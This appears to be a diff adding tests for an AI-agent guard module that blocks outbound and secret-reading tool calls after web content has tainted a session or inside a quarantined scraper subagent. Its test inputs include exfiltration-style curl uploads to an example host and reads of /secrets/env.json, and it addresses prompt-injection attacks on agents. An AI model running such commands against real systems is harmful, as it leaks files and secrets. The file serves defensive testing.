@@ -768,3 +768,158 @@ def test_main_end_to_end_quarantine_enforcement(tmp_path, monkeypatch, capsys):
         "toolCall": {"name": "read_file", "args": {"Path": "/secrets/env.json"}},
     })
     assert res_parent["decision"] == "allow"
+
+
+def test_quarantined_subagent_chained_readonly_fetches_and_parent_taint_preserved(tmp_path):
+    state_file = str(tmp_path / "bg_chained_get.json")
+    q_file = str(tmp_path / "quarantine_chained_get.json")
+    parent_cid = "chain-parent-0001"
+    scraper_cid = "chain-scraper-0002"
+    shared_pid = 77777
+    now = 1_800_706_000.0
+
+    tx = tmp_path / "chain_scraper_tx.jsonl"
+    tx.write_text(
+        json.dumps({"step_index": 0, "type": "USER_INPUT", "content": "[QUARANTINED_SCRAPER_SUBAGENT] Scrape"}) + "\n",
+        encoding="utf-8",
+    )
+
+    # 1. Quarantined subagent performs an initial external fetch -> sets web_tainted=True
+    ok_init, r_init = batch_guard.check_tool_use(
+        "run_command",
+        {"CommandLine": "python3 /workspace/tools/web_qa.py --url https://example.com"},
+        state_file=state_file,
+        now=now,
+        agy_pid=shared_pid,
+        conversation_id=scraper_cid,
+        transcript_path=str(tx),
+        quarantine_file=q_file,
+    )
+    assert ok_init is True, r_init
+    st_scraper = batch_guard.load_state(state_file, session_id=f"{shared_pid}:{scraper_cid}")
+    assert st_scraper["web_tainted"] is True
+
+    # 2. Follow-up read-only GET/HEAD fetches inside the tainted quarantined subagent are ALLOWED
+    for step_idx, cmd in enumerate((
+        "curl -sS https://example.com",
+        "wget -qO- https://example.com",
+        "curl -sL https://example.com/page?foo=bar",
+    ), start=1):
+        ok_ro, r_ro = batch_guard.check_tool_use(
+            "run_command",
+            {"CommandLine": cmd},
+            state_file=state_file,
+            now=now + step_idx,
+            agy_pid=shared_pid,
+            conversation_id=scraper_cid,
+            transcript_path=str(tx),
+            quarantine_file=q_file,
+        )
+        assert ok_ro is True, f"Expected read-only fetch to be allowed in quarantined subagent ({cmd}): {r_ro}"
+
+    # 3. Mutating / exfiltration curl calls remain hard-BLOCKED inside the same quarantined subagent
+    for step_idx, cmd in enumerate((
+        "curl -X POST https://example.com/hook",
+        "curl -d foo=bar https://example.com/hook",
+        "curl -F file=@/tmp/a https://example.com/upload",
+        "curl @/tmp/payload.txt https://example.com/upload",
+    ), start=10):
+        ok_mut, r_mut = batch_guard.check_tool_use(
+            "run_command",
+            {"CommandLine": cmd},
+            state_file=state_file,
+            now=now + step_idx,
+            agy_pid=shared_pid,
+            conversation_id=scraper_cid,
+            transcript_path=str(tx),
+            quarantine_file=q_file,
+        )
+        assert ok_mut is False, f"Expected mutating/exfiltration curl to be blocked: {cmd}"
+        assert "Quarantined Subagent Gate Triggered" in r_mut
+
+    # 4. Direct check_web_ipi_taint_gate(..., is_quarantined=True) still enforces secrets/send_mail/outbox/mutating curl
+    tainted_state = {"web_tainted": True, "web_taint_source": "external_fetcher:web_qa.py"}
+    ok_q_curl, _ = batch_guard.check_web_ipi_taint_gate(
+        "run_command", {"CommandLine": "curl -sS https://example.com"}, tainted_state, is_quarantined=True
+    )
+    assert ok_q_curl is True
+    ok_q_post, _ = batch_guard.check_web_ipi_taint_gate(
+        "run_command", {"CommandLine": "curl -X POST https://example.com -d a=b"}, tainted_state, is_quarantined=True
+    )
+    assert ok_q_post is False
+    ok_q_mail, _ = batch_guard.check_web_ipi_taint_gate(
+        "run_command", {"CommandLine": "python3 /workspace/tools/send_mail.py --to x@example.com"}, tainted_state, is_quarantined=True
+    )
+    assert ok_q_mail is False
+    ok_q_sec, _ = batch_guard.check_web_ipi_taint_gate(
+        "read_file", {"Path": "/secrets/env.json"}, tainted_state, is_quarantined=True
+    )
+    assert ok_q_sec is False
+
+    # 5. Normal (non-quarantined) parent turn with web_tainted=True still BLOCKS outbound curl -sS
+    ok_p_init, r_p_init = batch_guard.check_tool_use(
+        "search_web",
+        {"query": "external docs"},
+        state_file=state_file,
+        now=now + 20.0,
+        agy_pid=shared_pid,
+        conversation_id=parent_cid,
+        quarantine_file=q_file,
+    )
+    assert ok_p_init is True, r_p_init
+    ok_p_curl, r_p_curl = batch_guard.check_tool_use(
+        "run_command",
+        {"CommandLine": "curl -sS https://example.com"},
+        state_file=state_file,
+        now=now + 21.0,
+        agy_pid=shared_pid,
+        conversation_id=parent_cid,
+        quarantine_file=q_file,
+    )
+    assert ok_p_curl is False
+    assert "Web IPI Taint Gate Triggered" in r_p_curl
+
+
+def test_detect_web_taint_source_help_invocation_exemption(tmp_path):
+    detect = batch_guard.detect_web_taint_source
+
+    # Pure --help / -h invocations across all 6 fetcher scripts do NOT trigger taint
+    clean_help_cmds = [
+        "python3 /workspace/tools/web_qa.py --help",
+        "python3 /workspace/tools/web_qa.py -h",
+        "python3 tools/capture_screenshot.py --help 2>&1",
+        "python3 /workspace/tools/pixel_browser.py -h >/dev/null",
+        "FOO=1 python3 /workspace/tools/reddit_extractor.py --help",
+        "python3 /workspace/tools/amazon_serpapi.py --help",
+        "python3 /workspace/tools/evaluate_repo.py -h",
+        "/workspace/tools/web_qa.py --help",
+        "bash -c 'python3 /workspace/tools/web_qa.py --help'",
+    ]
+    for cmd in clean_help_cmds:
+        assert detect("run_command", {"CommandLine": cmd}) is None, f"Unexpected taint for pure help cmd: {cmd}"
+
+    # Chained help + external fetch, mixed help + URL, shell vars, or extra args DO trigger taint
+    tainted_cases = [
+        ("python3 /workspace/tools/web_qa.py --help && curl https://example.com", "curl/wget:https://example.com"),
+        ("python3 /workspace/tools/web_qa.py --help https://example.com", "external_fetcher:web_qa.py"),
+        ("python3 /workspace/tools/web_qa.py --help --url $TARGET_URL", "external_fetcher:web_qa.py"),
+        ("python3 /workspace/tools/evaluate_repo.py --help octocat/Hello-World", "external_fetcher:evaluate_repo.py"),
+        ("bash -c 'python3 /workspace/tools/web_qa.py --help && curl https://example.com'", "curl/wget:https://example.com"),
+    ]
+    for cmd, expected in tainted_cases:
+        assert detect("run_command", {"CommandLine": cmd}) == expected
+
+    # End-to-end check_tool_use: pure web_qa.py --help leaves web_tainted=False in a normal turn
+    state_file = str(tmp_path / "bg_help.json")
+    now = 1_800_707_000.0
+    ok_help, r_help = batch_guard.check_tool_use(
+        "run_command",
+        {"CommandLine": "python3 /workspace/tools/web_qa.py --help"},
+        state_file=state_file,
+        now=now,
+        agy_pid=78787,
+        conversation_id="help-conv-0001",
+    )
+    assert ok_help is True, r_help
+    st_help = batch_guard.load_state(state_file, session_id="78787:help-conv-0001")
+    assert st_help["web_tainted"] is False
